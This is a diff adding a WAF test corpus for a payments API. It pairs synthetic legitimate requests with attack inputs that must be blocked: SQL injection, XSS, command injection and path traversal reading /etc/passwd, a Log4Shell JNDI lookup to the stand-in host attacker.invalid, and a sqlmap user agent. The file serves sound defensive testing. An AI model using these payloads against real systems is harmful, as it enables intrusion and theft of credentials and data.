@@ -1,0 +1,59 @@
+# WAF evaluation corpus for the payments API.
+#
+# legitimate: requests real users of a Vietnamese payments app plausibly send.
+#   Each must reach the API and get its expected status. A 403 here is a
+#   false positive and is investigated, not deleted from the corpus.
+# attacks: controlled, well-known malicious inputs. Each must be blocked
+#   with a CRS rule from the expected family (expect_rules = rule ID prefixes).
+#
+# All accounts and people are synthetic.
+legitimate:
+  - {name: read-own-account, method: GET, path: /api/v1/accounts/acc_alice01, actor: alice, expect_status: 200}
+  - {name: list-own-transfers, method: GET, path: /api/v1/accounts/acc_alice01/transfers, actor: alice, expect_status: 200}
+  - {name: foreign-account-denied-by-api, method: GET, path: /api/v1/accounts/acc_bob01, actor: alice, expect_status: 404,
+     note: "authorization is the API's job; the WAF must let this through so the API can deny it"}
+  - {name: memo-plain-vietnamese, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Tiền ăn trưa thứ Hai"}}
+  - {name: memo-rent-with-dash, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Tien nha T12 - phong 3B"}}
+  - {name: memo-order-hash, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Hoan tien don hang #A-1029"}}
+  - {name: memo-split-ratio, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Chia 50/50 tien taxi :)"}}
+  - {name: memo-quoted-title, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Ve xem phim 'Lat Mat 8' & bap nuoc"}}
+  - {name: memo-heart, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Cam on ban nhieu <3"}}
+  - {name: memo-semicolon-list, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "2x ca phe; 1x tra dao; banh mi"}}
+  - {name: memo-select-word, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Select Coffee - order from union square shop"}}
+  - {name: memo-email, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Hoa don gui ve bob@example.com"}}
+  - {name: memo-invoice-url, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Thanh toan https://example.com/invoice?id=42"}}
+  - {name: memo-math, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Tien dien: 1=1 phan, nuoc: 2 phan (or 3 neu thang 12)"}}
+  - {name: memo-shell-ish, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_status: 201, body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1000, memo: "Tra no | gop qua & tien ship"}}
+attacks:
+  - {name: sqli-union-query, category: sqli, method: GET, actor: alice, expect_rules: ["942"],
+     path: "/api/v1/accounts/acc_alice01?sort=1%27%20UNION%20SELECT%20password%20FROM%20users--"}
+  - {name: sqli-tautology-body, category: sqli, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_rules: ["942"], body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1, memo: "x' OR '1'='1' --"}}
+  - {name: xss-script-query, category: xss, method: GET, actor: alice, expect_rules: ["941"],
+     path: "/api/v1/accounts/acc_alice01?q=%3Cscript%3Ealert(1)%3C/script%3E"}
+  - {name: xss-event-handler-body, category: xss, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_rules: ["941"], body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1, memo: "<img src=x onerror=alert(1)>"}}
+  - {name: rce-in-memo, category: rce, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_rules: ["932"], body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1, memo: "x; cat /etc/passwd"}}
+  - {name: sqli-union-in-memo, category: sqli, method: POST, path: /api/v1/transfers, actor: alice, idempotency_key: auto,
+     expect_rules: ["942"], body: {from_account: acc_alice01, to_account: acc_bob01, amount_minor: 1, memo: "1 UNION SELECT owner_id FROM accounts"}}
+  - {name: lfi-traversal, category: lfi, method: GET, actor: alice, expect_rules: ["930"],
+     path: "/api/v1/accounts/acc_alice01?file=../../../../etc/passwd"}
+  - {name: rce-command-injection, category: rce, method: GET, actor: alice, expect_rules: ["932"],
+     path: "/api/v1/accounts/acc_alice01?host=127.0.0.1%3Bcat%20/etc/passwd"}
+  - {name: java-log4shell-header, category: java, method: GET, actor: alice, expect_rules: ["944"],
+     path: /api/v1/accounts/acc_alice01, headers: {X-Api-Version: "${jndi:ldap://attacker.invalid/a}"}}
+  - {name: scanner-user-agent, category: scanner, method: GET, path: /api/v1/accounts/acc_alice01, actor: alice,
+     expect_rules: ["913"], headers: {User-Agent: "sqlmap/1.8"}}
